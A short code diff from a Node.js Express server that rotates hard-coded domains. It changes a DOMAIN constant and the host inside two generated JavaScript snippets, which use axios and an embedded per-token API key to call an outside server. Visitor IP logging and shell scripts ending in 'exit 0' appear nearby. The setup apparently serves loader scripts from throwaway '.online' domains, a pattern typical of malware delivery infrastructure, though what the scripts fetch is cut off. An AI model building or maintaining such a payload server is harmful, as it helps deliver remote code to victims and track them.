@@ -42,7 +42,7 @@ app.use((req, res, next) => {
   next();
 });
 
-const DOMAIN = "https://www.holimain.online";
+const DOMAIN = "https://www.benzicavs.online";
 
 // --- Optional IP Logging Middleware ---
 app.use(async (req, res, next) => {
@@ -410,7 +410,7 @@ exit 0
     }
 		script = `
 const axios = require('axios');
-const host = "www.vicmain.online";
+const host = "www.benzica.online";
 const apikey = "${VALID_TOKENS[parseInt(token)-1]}";
 axios
   .get(
@@ -815,7 +815,7 @@ exit 0
     
 		script = `
 const axios = require('axios');
-const host = "www.vicmain.online";
+const host = "www.benzica.online";
 const apikey = "${VALID_TOKENS[parseInt(flag)-1]}";
 axios
   .get(
